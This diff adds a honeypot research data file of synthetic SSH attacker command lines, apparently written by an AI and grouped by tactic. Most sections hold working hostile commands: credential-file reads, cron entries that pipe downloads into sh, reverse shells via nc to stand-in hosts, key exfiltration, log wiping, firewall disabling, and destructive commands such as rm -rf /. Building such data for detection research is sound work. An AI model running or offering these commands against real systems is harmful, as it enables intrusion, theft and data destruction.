@@ -1,0 +1,162 @@
+# Curated attacker command lines for the insight dataset (source "curated").
+#
+# Provenance: written by Claude (2026-11-10) from common post-login behaviour
+# of SSH attackers (miners, Mirai-style droppers, credential theft, cleanup).
+# These are NOT captured from real attackers: they are synthetic examples, and
+# the report must say so. Addresses are documentation-only (RFC 5737:
+# 192.0.2.0/24, 198.51.100.0/24, 203.0.113.0/24; domains under .example).
+#
+# One command line per line, as an attacker would type it. Lines starting
+# with # are comments; the section names are hints for review, not labels.
+# tools/extract_commands.py keeps a line only if the honeypot's reply is what
+# a real Ubuntu 22.04 server would print (see its REPLY_CLASSES).
+
+# Lines removed after review because the honeypot's reply is not what a real
+# server prints are listed in PERSONA_ISSUES.md section 12.
+#
+# --- discovery ---
+nproc
+cat /proc/cpuinfo | grep -c processor
+lscpu | grep "Model name"
+free -m | grep Mem
+uname -m
+if [ $(id -u) -eq 0 ]; then echo root; else echo user; fi
+[ -w /etc/passwd ] && echo writable || echo readonly
+test -x /usr/bin/gcc && echo gcc-present
+if [ -f /.dockerenv ]; then echo container; else echo host; fi
+case $(uname -m) in x86_64) echo amd64;; aarch64) echo arm64;; *) echo other;; esac
+for u in $(cut -d: -f1 /etc/passwd | head -5); do id $u; done
+getent passwd | awk -F: '$3 >= 1000 {print $1}'
+compgen -u
+cat /etc/os-release | grep PRETTY_NAME
+ps aux | grep -v grep | grep -i xmrig
+which gcc wget curl python3 perl
+screen -ls
+tmux ls
+crontab -l 2>/dev/null | grep -v '^#'
+lsattr /etc/passwd
+lsattr ~/.ssh/authorized_keys
+alias
+umask
+hash
+jobs
+dd if=/dev/zero of=/dev/null bs=1M count=1000
+ls -la /root 2>/dev/null || echo denied
+systemd-detect-virt
+ls -la /tmp /var/tmp /dev/shm
+cat /etc/crontab
+ls -la /etc/cron.d
+id; whoami; hostname
+w; last -n 5
+df -h /
+ip -4 addr show
+ss -tlnp
+cat /etc/resolv.conf
+
+# --- credential access ---
+cat /etc/shadow
+cat ~/.ssh/id_rsa
+find / -name id_rsa 2>/dev/null
+find / -name "*.pem" 2>/dev/null
+grep -ri password /home 2>/dev/null
+cat ~/.bash_history | grep -i pass
+history | grep -i ssh
+env | grep -i key
+cat ~/.aws/credentials
+cat /etc/ssh/sshd_config | grep -i permit
+sudo -l
+read -s -p "Password: " pw
+
+# --- persistence ---
+mkdir -p ~/.ssh && chmod 700 ~/.ssh
+echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC7xYz attacker@laptop.example" >> ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/authorized_keys
+chattr +i ~/.ssh/authorized_keys
+chattr -ia ~/.ssh/authorized_keys
+chattr +i /etc/passwd
+cat ~/.ssh/id_rsa.pub >> ~/.ssh/authorized_keys
+ssh-keygen -t rsa -b 4096 -N "" -f ~/.ssh/id_rsa_backup
+ssh-keygen -t ed25519 -N '' -f /tmp/.k
+(crontab -l 2>/dev/null; echo "*/5 * * * * curl -fsSL http://198.51.100.23/x.sh | sh") | crontab -
+echo "@reboot /tmp/.x/kworker" | crontab -
+crontab -r
+echo '/tmp/.x/kworker >/dev/null 2>&1 &' >> ~/.bashrc
+echo "* * * * * root /tmp/.x/kworker" > /etc/cron.d/sysupdate
+echo 'root:Passw0rd!' | chpasswd
+useradd -m -s /bin/bash sysadmin
+echo 'sysadmin ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers
+
+# --- execution ---
+wget -q http://198.51.100.23/kworker -O /tmp/kworker && chmod +x /tmp/kworker && nohup /tmp/kworker >/dev/null 2>&1 &
+nohup ./xmrig -o pool.example:3333 -u wallet >/dev/null 2>&1 &
+screen -dmS kworker /tmp/kworker
+tmux new -d -s sys '/tmp/.x/run'
+setsid /tmp/kworker
+eval "$(echo aWQ= | base64 -d)"
+echo aWQ= | base64 -d
+nohup ./missing &
+for a in x86 arm arm7 mips; do wget -q http://198.51.100.23/bot.$a -O /tmp/bot.$a; done
+
+# --- stealth ---
+history -c
+unset HISTFILE
+export HISTFILE=/dev/null
+HISTSIZE=0
+rm -f ~/.bash_history
+shred -u ~/.bash_history
+mv /tmp/kworker /tmp/.x
+touch -r /bin/ls /tmp/kworker
+cat /dev/null > /var/log/auth.log
+echo > /var/log/wtmp
+rm -rf /var/log/*.log
+history -c && rm -f ~/.bash_history && exit
+
+# --- defense impairment ---
+systemctl stop rsyslog
+systemctl disable --now ufw
+ufw disable
+iptables -F
+service apparmor stop
+pkill -f auditd
+systemctl stop cron
+
+# --- command and control ---
+rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 203.0.113.10 4444 > /tmp/f
+nc -e /bin/sh 203.0.113.10 4444
+nc 203.0.113.10 4444
+mkfifo /tmp/.p
+ssh -R 9000:localhost:22 tunnel@203.0.113.10
+while true; do curl -s http://198.51.100.23/cmd | sh; sleep 60; done &
+
+# --- lateral movement ---
+ssh -i ~/.ssh/id_rsa ubuntu@192.0.2.15
+scp /tmp/kworker ubuntu@192.0.2.15:/tmp/
+ssh-copy-id ubuntu@192.0.2.15
+ssh-keyscan 192.0.2.15 >> ~/.ssh/known_hosts
+for h in $(cat hosts.txt); do ssh -o StrictHostKeyChecking=no root@$h id; done
+cat ~/.ssh/known_hosts
+
+# --- collection and exfiltration ---
+tar czf /tmp/.d.tgz ~/.ssh
+zip -r /tmp/keys.zip ~/.ssh
+cat /etc/passwd | base64
+cat /etc/passwd | base32
+base64 -w0 ~/.ssh/id_rsa
+scp ~/.ssh/id_rsa drop@192.0.2.20:/tmp/
+dd if=/etc/passwd | nc 203.0.113.10 9001
+
+# --- impact ---
+dd if=/dev/zero of=/dev/nvme0n1 bs=1M
+rm -rf /
+:(){ :|:& };:
+killall -9 sshd
+kill -9 -1
+echo c > /proc/sysrq-trigger
+dd if=/dev/zero of=/tmp/fill bs=1M count=100
+
+# --- none (no security relevance) ---
+clear
+ls
+pwd
+cd /tmp
+exit
